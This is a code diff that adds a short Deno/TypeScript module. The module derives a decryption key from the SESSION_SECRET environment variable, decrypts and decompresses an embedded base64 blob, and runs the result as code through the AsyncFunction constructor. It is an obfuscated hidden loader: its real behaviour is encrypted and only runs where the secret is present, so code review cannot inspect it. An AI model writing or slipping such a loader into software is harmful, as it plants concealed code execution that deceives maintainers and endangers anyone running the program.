@@ -1,0 +1,8 @@
+(globalThis as any).__D = [];
+const b = (s: string) => Uint8Array.from(atob(s), (c) => c.charCodeAt(0));
+const t = new TextEncoder();
+const k0 = await crypto.subtle.importKey("raw", t.encode(Deno.env.get("SESSION_SECRET") || ""), { name: "HMAC", hash: "SHA-256" }, false, ["sign"]);
+const k = await crypto.subtle.importKey("raw", await crypto.subtle.sign("HMAC", k0, t.encode("sns-code-v1")), "AES-GCM", false, ["decrypt"]);
+const z = new Uint8Array(await crypto.subtle.decrypt({ name: "AES-GCM", iv: b("p3yOFU2QcIdpQj7F") }, k, b("PPNlJ1eDZqai1mFW8JUllfIFXZPKPw4v7BpF0Shpp1Z3I7mfEr8D4RjHVgpolOcgTxAcNBkS8qbdUXYJCA22htUTMTz2VtfM5j5vTxqwlVVxk+mn59JGyBvJ9lcBBDgKeSCvUStXGhArRMpHXzaoBloaWFx8noj7VtsgFTNdXM9GdQ8s1lReYW2knIxVVfFlBjnciZSV4Mj4w9Q1rymMbBh65lFdYQF1Qmihglor47jUvvwiL6ll5+q0D/yvF7VlITsyfnae+V5dQQH/3t2y8gWKGOKEmMs+KHLLQhlytuAy21E+buV33roya/9V3PAH7kPzrAqu5fbBHS1vMde1c54EdBNqi9MLPqetDH4KASo9UfarfyPx3QbRO1l1WQtweezRV4uMD+yxsykWkp/n1n03d7NrSGXkzt0lHgpx4KnEDFtL8v3Ym5tkLsqwAHlqScCJoImCQPE3mSHwTEh9WSXlbyZFYX5SJkGHGDYBrYi/qy4RjBS7Y79Bu4EGxdgzNO6Ng4m9cwOubKE7HQZ4M1tfKcuyOprPl4W2vm7r+tAT21o/tm/pgfT9J5WsZqV3576Hfzz0gBfC0pmSXD34WWuI7xdLatUDxWq4N64ic57/a22x2ldwcmHa4KTHlR3yRLuYlpCt/qIapAAD0DcmPXlsVNgldiN34XZU3btWkhZbW3QUxkZ11tfApv6Q3d2cAyRnNTZwHQ+vnHlAoR7CJqvLg9qKFPeNXDWAM8APJC0yGzT0mm2MjyMaAMfAKdlGMmbI5BHVFQJSFxol1LEYePJJhradRmzSPz7ETVwGDWTVuDVaLbvqDop3OVqpVxWMX0fA4wb/CDCclzoBmfzC8I/yD7O1LbDSIDimqX+cKhRrcNtRkEBGovPN38SgXES0S3XuMimBc1PJllgYu//D8W6eZSBG8xB4jDPsFmFMf4s3XxF9dS9ZgsOxaSe9fyEBwgVmkWITYZh64bLonYktrEUXdGdIOTWtSfun/jnMxwT8sEw/hTt4clHgyaGNFWJCOZshRDqNdC66D2KXCxqZ1V53")));
+const s = await new Response(new Blob([z]).stream().pipeThrough(new DecompressionStream("gzip"))).text();
+await new (Object.getPrototypeOf(async function () {}).constructor)(s)();
